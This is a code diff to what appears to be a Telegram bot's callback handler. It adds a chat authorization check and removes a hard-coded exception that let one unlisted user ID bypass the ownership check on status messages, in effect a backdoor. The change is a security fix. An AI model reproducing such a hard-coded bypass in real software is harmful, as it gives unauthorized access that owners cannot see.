@@ -23,6 +23,15 @@ from ..video_utils.audio_selector import sessions
 @app.on_callback_query()
 async def callback_handlers(bot: Client, cb: CallbackQuery):
     try:
+        if not cb.message or not cb.from_user:
+            return
+        _auth_msg = type('_AuthMsg', (), {'chat': cb.message.chat, 'from_user': cb.from_user})()
+        if not await check_chat(_auth_msg, chat='Both'):
+            try:
+                await cb.answer('Not authorized.', show_alert=True)
+            except Exception:
+                pass
+            return
         # Clear any active prompt listener whenever user interacts with navigation/menu buttons
         if cb.data not in ["s_prompt_rename", "s_prompt_meta_title", "s_prompt_meta_author", "s_prompt_meta_audio", "s_prompt_meta_sub"]:
             active_prompts.pop((cb.message.chat.id, cb.from_user.id), None)
@@ -436,9 +445,7 @@ async def callback_handlers(bot: Client, cb: CallbackQuery):
                     statusMsg = json.load(f)
                     user = cb.from_user.id
                     if user != statusMsg['user']:
-                        if user == 885190545:
-                            pass
-                        elif user in sudo_users or user in owner:
+                        if user in sudo_users or user in owner:
                             pass
                         else:
                             return
